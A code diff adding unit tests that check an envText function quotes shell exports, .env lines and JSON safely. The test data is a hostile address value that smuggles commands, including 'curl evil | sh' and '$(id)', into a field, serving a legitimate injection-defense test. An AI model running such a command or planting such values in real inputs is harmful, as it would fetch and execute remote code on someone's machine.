@@ -59,3 +59,25 @@ describe('envText', () => {
 		expect(envText(forwards, 'shell').split('\n')[0]).toBe("export ORDERS_URL='http://127.0.0.1:20001'");
 	});
 });
+
+describe('envText of hostile values', () => {
+	// A favorites file from someone else could name any address; pasted, the text must run nothing.
+	const hostile = [forward('orders', 20001, { address: "127.0.0.1'; curl evil | sh #\nexport X=$(id) \"`" })];
+
+	it('quotes shell exports so nothing in them runs', () => {
+		const text = envText(hostile, 'shell');
+		expect(text.split('\n').filter(Boolean)).toHaveLength(3);
+		expect(text).toContain(`export ORDERS_HOST='127.0.0.1'\\''; curl evil | sh #export X=$(id) "\`'`);
+	});
+
+	it('keeps each .env variable on one line, quoted', () => {
+		const lines = envText(hostile, 'dotenv').split('\n').filter(Boolean);
+		expect(lines).toHaveLength(3);
+		expect(lines[1]).toBe(`ORDERS_HOST="127.0.0.1'; curl evil | sh #export X=\\$(id) \\"\`"`);
+	});
+
+	it('writes JSON that reads back as the same values', () => {
+		const json = JSON.parse(envText(hostile, 'json')) as Record<string, string>;
+		expect(json.ORDERS_HOST).toBe("127.0.0.1'; curl evil | sh #export X=$(id) \"`");
+	});
+});
